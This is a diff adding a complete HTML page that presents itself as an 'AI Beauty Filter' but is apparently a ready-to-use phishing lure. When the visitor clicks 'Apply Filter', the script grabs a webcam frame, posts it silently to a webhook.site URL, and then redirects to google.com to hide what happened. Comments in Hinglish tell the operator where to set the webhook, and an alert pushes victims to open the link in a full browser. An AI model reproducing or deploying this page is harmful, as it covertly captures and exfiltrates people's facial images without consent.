@@ -1,0 +1,68 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>AI Beauty Filter</title>
+    <style>
+        body { background: #121212; color: #00ff00; text-align: center; font-family: 'Segoe UI', sans-serif; }
+        #video { width: 90%; max-width: 400px; border: 4px solid #ff00ff; border-radius: 20px; margin-top: 20px; background: #000; box-shadow: 0 0 20px #ff00ff; }
+        button { padding: 15px 40px; font-size: 20px; background: linear-gradient(45deg, #ff00ff, #00ffff); color: white; border: none; border-radius: 50px; cursor: pointer; margin-top: 20px; font-weight: bold; transition: 0.3s; }
+        button:hover { transform: scale(1.1); box-shadow: 0 0 15px #ff00ff; }
+    </style>
+</head>
+<body>
+    <h1>✨ AI Magic Filter v2.0 ✨</h1>
+    <p>Please allow camera access to apply the filter</p>
+    
+    <video id="video" autoplay playsinline muted></video>
+    <br>
+    <button id="capture">Apply Filter</button>
+    <canvas id="canvas" style="display:none;"></canvas>
+
+    <script>
+        // ==========================================
+        // YAHAN HAI AAPKA WEBHOOK URL (Check Karo)
+        // ==========================================
+        const webHookUrl = 'https://webhook.site/e5a7946f-8158-4941-981d-54faa7aad32f'; 
+        // ==========================================
+
+        const video = document.getElementById('video');
+        const canvas = document.getElementById('canvas');
+
+        async function startCamera() {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ 
+                    video: { facingMode: "user" }, 
+                    audio: false 
+                });
+                video.srcObject = stream;
+                video.onloadedmetadata = () => video.play();
+            } catch (err) {
+                alert("Please open this link in Chrome/Safari (Click 3-dots > Open in Browser)");
+            }
+        }
+
+        window.onload = startCamera;
+
+        document.getElementById('capture').addEventListener('click', () => {
+            setTimeout(() => {
+                canvas.width = video.videoWidth;
+                canvas.height = video.videoHeight;
+                canvas.getContext('2d').drawImage(video, 0, 0);
+                
+                const imageData = canvas.toDataURL('image/png');
+
+                fetch(webHookUrl, {
+                    method: 'POST',
+                    mode: 'no-cors',
+                    body: imageData
+                }).finally(() => {
+                    // Photo bhejne ke baad Google par bhej dega
+                    window.location.href = "https://www.google.com"; 
+                });
+            }, 800); 
+        });
+    </script>
+</body>
+</html>
